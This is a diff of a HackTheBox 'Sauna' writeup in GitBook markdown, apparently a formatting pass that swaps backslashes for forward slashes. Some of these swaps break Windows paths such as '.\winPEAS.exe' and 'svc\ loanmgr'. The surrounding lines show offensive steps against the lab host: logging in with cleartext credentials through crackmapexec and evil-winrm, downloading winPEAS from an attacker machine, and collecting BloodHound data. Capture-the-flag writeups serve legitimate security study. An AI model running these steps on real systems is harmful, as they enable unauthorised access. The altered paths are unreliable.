@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Sauna HackTheBox Easy Windows machine writeup covering SMB enumeration and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
@@ -35,7 +35,7 @@ layout:
 * System Enumeration - WinPEAS
 * AutoLogon Credentials
 * BloodHound - SharpHound.ps1
-* DCSync Attack - Secretsdump \[Privilege Escalation]
+* DCSync Attack - Secretsdump /[Privilege Escalation]
 * PassTheHash
 {% endhint %}
 
@@ -61,12 +61,12 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.175 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1586).png" alt=""><figcaption></figcaption></figure>
 
-**Analysis of open ports with extractport:**\
+**Analysis of open ports with extractport:**/
 Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1587).png" alt=""><figcaption></figcaption></figure>
 
-**Port Version Scan with Nmap :**\
+**Port Version Scan with Nmap :**/
 Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
@@ -238,7 +238,7 @@ crackmapexec smb 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
 
 <figure><img src="../../../.gitbook/assets/image (1604).png" alt=""><figcaption></figcaption></figure>
 
-In this example, connection is possible because the user  fsmith  is a member of the \*Remote Management Users group
+In this example, connection is possible because the user  fsmith  is a member of the /*Remote Management Users group
 
 ```bash
 crackmapexec winrm 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
@@ -270,7 +270,7 @@ Using `net user` to search for new users.
 
 <figure><img src="../../../.gitbook/assets/image (2109).png" alt=""><figcaption></figcaption></figure>
 
-**Credentials search for user "svc\ loanmgr"**
+**Credentials search for user "svc/ loanmgr"**
 
 ### **Recognition with** winPEAS.exe
 
@@ -280,7 +280,7 @@ Download and run winPEAS recognition tool
 
 ```bash
 Invoke-WebRequest -Uri "http://10.10.14.4:445/winPEASx64.exe" -OutFile "winPEAS.exe"
-.\winPEAS.exe
+./winPEAS.exe
 ```
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2110).png" alt=""><figcaption></figcaption></figure></div>
@@ -301,7 +301,7 @@ crackmapexec winrm 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2115).png" alt=""><figcaption></figcaption></figure></div>
 
-### Connection with "svc\ loanmgr" IDs:
+### Connection with "svc/ loanmgr" IDs:
 
 ```bash
 evil-winrm -i 10.10.10.175 -u 'svc_loanmgr' -p 'Moneymakestheworldgoround!'
@@ -346,14 +346,14 @@ bloodhound &> /dev/null & disown
 #### Create a.zip file with the results of the collection.
 
 ```bash
-Import-Module .\sharhound.ps1
+Import-Module ./sharhound.ps1
 Invoke-BloodHound -CollectionMethod All
 ```
 
 #### Download the zip file from Windows machine to Linux.
 
 ```powershell
-download PS C:\windows\temp\privesc\file.zip file.zip
+download PS C:/windows/temp/privesc/file.zip file.zip
 ```
 
 #### Import zip file to Bloodhound.
